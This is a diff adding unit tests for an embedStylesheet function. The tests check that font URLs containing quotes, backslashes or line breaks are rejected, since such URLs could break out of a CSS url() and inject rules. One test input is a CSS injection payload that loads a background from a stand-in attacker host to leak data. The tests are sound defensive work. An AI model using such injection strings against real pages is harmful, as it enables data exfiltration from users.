@@ -49,6 +49,24 @@ describe("the embedded stylesheet", () => {
     expect(page).toContain('url("/fonts/Other.ttf")');
   });
 
+  it.each([
+    ["a quote", 'x.ttf"); } body { background: url("https://attacker.example/leak'],
+    ["a backslash", "x.ttf\\22 ); } body { color: red"],
+    ["a line feed", "x.ttf\n} body { color: red"],
+    ["a carriage return", "x.ttf\r} body { color: red"],
+    ["a form feed", "x.ttf\f} body { color: red"],
+  ])("refuses a font URL holding %s, which would end url(\"…\") and add rules to the page", (_what, url) => {
+    expect(() => embedStylesheet('@font-face { src: url("/fonts/Plex.ttf"); }', "glass", { "Plex.ttf": url })).toThrow(
+      /The URL given for the font file Plex\.ttf holds a quote, a backslash or a line break/,
+    );
+  });
+
+  it("writes a font URL holding none of those as it is given", () => {
+    const url = "https://cdn.example/fonts/Plex.ttf?v=1&x=%22#a'b";
+    const { page } = embedStylesheet('@font-face { src: url("/fonts/Plex.ttf"); }', "glass", { "Plex.ttf": url });
+    expect(page).toContain(`url("${url}")`);
+  });
+
   it("ends a top-level statement at its semicolon, not at one inside its string, and drops a comment left open at the end", () => {
     const { page, shadow } = embedStylesheet('@import "a\\";b.css"; @font-face { font-family: "Plex"; } /* open', "glass");
     expect(shadow).toContain('@import "a\\";b.css";');
